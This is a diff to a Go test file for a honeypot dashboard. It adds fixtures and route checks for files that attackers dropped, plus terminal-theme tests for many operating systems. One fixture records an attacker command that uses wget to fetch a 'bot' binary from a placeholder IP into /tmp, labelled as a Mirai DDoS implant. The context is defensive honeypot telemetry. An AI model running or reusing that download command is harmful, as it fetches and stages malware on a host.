@@ -46,6 +46,7 @@ func TestMasterWebEndToEnd(t *testing.T) {
 	}
 
 	// Authorized gzipped session upload.
+	const sampleSHA = "abcdef0123456789abcdef0123456789abcdef0123456789abcdef0123456789"
 	now := time.Now().UTC().Truncate(time.Second)
 	bundle := ingest.SessionBundle{
 		SID:           "deadbeef1234",
@@ -65,6 +66,18 @@ func TestMasterWebEndToEnd(t *testing.T) {
 		Events: []ingest.Event{
 			{TS: now, Kind: "login", Output: "Oracle Corporation SunOS 5.11\n"},
 			{TS: now.Add(time.Second), Kind: "cmd", Input: "apt-get update", Output: "\x1b]0;evil\x07-bash: apt-get: command not found\n", ExitCode: 127},
+		},
+		Samples: []ingest.Sample{
+			{
+				TS:       now.Add(2 * time.Second),
+				SHA256:   sampleSHA,
+				Size:     98304,
+				FileType: "ELF 64-bit x86_64",
+				Op:       "write",
+				Path:     "/tmp/.bot",
+				Command:  "wget http://198.51.100.3/bot -O /tmp/.bot",
+				Verdict:  `{"status":"analyzed","severity":"hostile","reason":"Mirai variant","findings":[{"id":"net/raw-socket","desc":"Opens raw sockets for SYN flood","crit":5}]}`,
+			},
 		},
 	}
 	var gz bytes.Buffer
@@ -94,6 +107,9 @@ func TestMasterWebEndToEnd(t *testing.T) {
 	if resp.ID == "" || resp.PersonalityHash == "" || !resp.NewSpecies {
 		t.Fatalf("unexpected ingest response: %+v", resp)
 	}
+	if err := st.SaveSampleDesc(ctx, sampleSHA, "An x86_64 Mirai DDoS implant dropped onto a SPARC Solaris host."); err != nil {
+		t.Fatalf("save sample desc: %v", err)
+	}
 
 	// Verify all showcase routes render cleanly.
 	routes := []struct {
@@ -102,7 +118,12 @@ func TestMasterWebEndToEnd(t *testing.T) {
 		contain string
 	}{
 		{"/", "text/html", "sparky-t4"},
+		{"/s/" + resp.ID, "text/html", `data-os-term="solaris"`},
+		{"/s/" + resp.ID, "text/html", "dtterm — sparky-t4"},
 		{"/s/" + resp.ID, "text/html", "apt-get update"},
+		{"/s/" + resp.ID, "text/html", "ELF 64-bit x86_64"},
+		{"/s/" + resp.ID, "text/html", "https://sha256.is/" + sampleSHA},
+		{"/s/" + resp.ID, "text/html", "Mirai DDoS implant"},
 		{"/s/" + resp.ID + ".txt", "text/plain", "ATOMDRIFT BOT BLOTTER"},
 		{"/s/" + resp.ID + ".cast", "application/x-asciicast", `"version":2`},
 		{"/s/" + resp.ID + "/card.svg", "image/svg+xml", "<svg"},
@@ -111,13 +132,18 @@ func TestMasterWebEndToEnd(t *testing.T) {
 		{"/ip/203.0.113.42", "text/html", "MOOD SWINGS BY TARGET OS"},
 		{"/hosts", "text/html", "sparky-t4"},
 		{"/host/sparky-t4", "text/html", "HONEYPOT DOSSIER"},
-		{"/host/sensor-sol/sparky-t4/solaris11", "text/html", "HONEYPOT DOSSIER"},
+		{"/host/sensor-sol/sparky-t4/solaris11", "text/html", "FILES DROPPED ON sparky-t4"},
+		{"/host/sensor-sol/sparky-t4/solaris11", "text/html", "/sample/" + sampleSHA},
 		{"/sessions?password=123456&q=apt-get", "text/html", "203.0.113.42"},
 		{"/stats", "text/html", "MOST OPTIMISTIC CREDENTIALS"},
 		{"/stats.txt", "text/plain", "BOT SHAME TELEMETRY"},
 		{"/awards", "text/html", "HALL OF SHAME"},
 		{"/diff", "text/html", "CULTURE SHOCK DIFF"},
 		{"/samples", "text/html", "CONFISCATED LOOT"},
+		{"/samples?verdict=hostile&q=x86_64", "text/html", "https://sha256.is/" + sampleSHA},
+		{"/sample/" + sampleSHA, "text/html", "net/raw-socket"},
+		{"/sample/" + sampleSHA, "text/html", "Mirai DDoS implant"},
+		{"/sample/" + sampleSHA, "text/html", "https://sha256.is/" + sampleSHA},
 		{"/live", "text/html", "LIVE POLICE SCANNER"},
 		{"/robots.txt", "text/plain", "cousins"},
 		{"/static/style.css", "text/css", "--accent"},
@@ -212,5 +238,86 @@ func TestSessionsPaginationPreservesFilters(t *testing.T) {
 	b2 := w2.Body.String()
 	if !strings.Contains(b2, "page 2") || !strings.Contains(b2, "prev") || strings.Contains(b2, "offset=4") {
 		t.Fatalf("unexpected page 2 pagination output:\n%s", b2)
+	}
+}
+
+func TestAllPersonalitiesHaveAuthenticThemes(t *testing.T) {
+	cssBytes, err := assetsFS.ReadFile("static/style.css")
+	if err != nil {
+		t.Fatalf("read embedded style.css: %v", err)
+	}
+	css := string(cssBytes)
+
+	cases := []struct {
+		env      string
+		osName   string
+		wantSkin string
+	}{
+		{"solaris11", "Oracle Solaris 11.2 SPARC", "solaris"},
+		{"aix", "IBM AIX 7.3 TL2 (POWER9 LPAR)", "aix"},
+		{"hpux", "HP-UX 11iv3", "hpux"},
+		{"irix", "SGI IRIX 6.5", "irix"},
+		{"ultrix", "DEC ULTRIX 4.5", "ultrix"},
+		{"openvms", "VSI OpenVMS V9.2 x86_64", "vms"},
+		{"unicos", "UNICOS/mk 10.0.0", "unicos"},
+		{"nextstep", "NeXTSTEP 3.3", "nextstep"},
+		{"plan9", "Plan 9 from Bell Labs (9front amd64)", "plan9"},
+		{"haiku", "Haiku R1/beta5 x86_64", "haiku"},
+		{"beos", "BeOS 5.0.3", "beos"},
+		{"windows11", "Microsoft Windows 11 Pro (x64, RTX 4090)", "windows"},
+		{"windows", "Microsoft Windows NT", "winnt"},
+		{"freebsd-amd64", "FreeBSD 15.1-RELEASE amd64", "freebsd"},
+		{"openbsd-arm64", "OpenBSD 8.0 arm64", "openbsd"},
+		{"netbsd-vax", "NetBSD 10.1/vax (VAXstation 4000/90)", "netbsd"},
+		{"hurd", "GNU/Hurd 0.9", "hurd"},
+		{"debian-riscv", "Debian GNU/Linux 13 (trixie) riscv64", "debian"},
+		{"ubuntu-amd64", "Ubuntu 24.04.5 LTS x86_64", "ubuntu"},
+		{"fedora", "Fedora Linux 42 (Server Edition) x86_64", "fedora"},
+		{"rhel", "Red Hat Enterprise Linux 9", "rhel"},
+		{"gentoo", "Gentoo Linux", "gentoo"},
+		{"wolfi", "Wolfi Linux", "wolfi"},
+		{"openwrt", "OpenWrt 24.10.1 mipsel (Dropbear + BusyBox)", "openwrt"},
+	}
+
+	seenSkins := make(map[string]bool, len(cases))
+	for _, tc := range cases {
+		got := osTermTheme(tc.env, tc.osName)
+		if got != tc.wantSkin {
+			t.Errorf("osTermTheme(%q, %q) = %q, want %q", tc.env, tc.osName, got, tc.wantSkin)
+		}
+		seenSkins[got] = true
+		if _, ok := osThemeCatalog[got]; !ok {
+			t.Errorf("skin %q missing from osThemeCatalog", got)
+		}
+		if title := osTermTitle(tc.env, tc.osName, "root", "testbox"); title == "" {
+			t.Errorf("skin %q produced empty osTermTitle", got)
+		}
+		if label := osTermLabel(tc.env, tc.osName); label == "" || label == "Linux Terminal" {
+			t.Errorf("skin %q missing dedicated osTermLabel (got %q)", got, label)
+		}
+		selector := `[data-os-term="` + got + `"]`
+		if !strings.Contains(css, selector) {
+			t.Errorf("embedded style.css missing CSS rules for %s", selector)
+		}
+	}
+	if len(seenSkins) != len(cases) {
+		t.Errorf("expected %d distinct OS terminal skins, got %d", len(cases), len(seenSkins))
+	}
+
+	// Verify authentic OS-specific prompts.
+	if p := osPromptFor("windows11", "Windows 11", "ops", "winbox"); p != `PS C:\Users\ops> ` {
+		t.Errorf("windows11 prompt = %q", p)
+	}
+	if p := osPromptFor("windows", "Microsoft Windows NT", "Administrator", "nt4"); p != `C:\WINNT\system32> ` {
+		t.Errorf("winnt prompt = %q", p)
+	}
+	if p := osPromptFor("openvms", "OpenVMS", "SYSTEM", "vax1"); p != "$ " {
+		t.Errorf("openvms prompt = %q", p)
+	}
+	if p := osPromptFor("plan9", "Plan 9", "glenda", "cpu9"); p != "cpu9% " {
+		t.Errorf("plan9 prompt = %q", p)
+	}
+	if p := osPromptFor("haiku", "Haiku", "user", "shredder"); p != "~> " {
+		t.Errorf("haiku prompt = %q", p)
 	}
 }
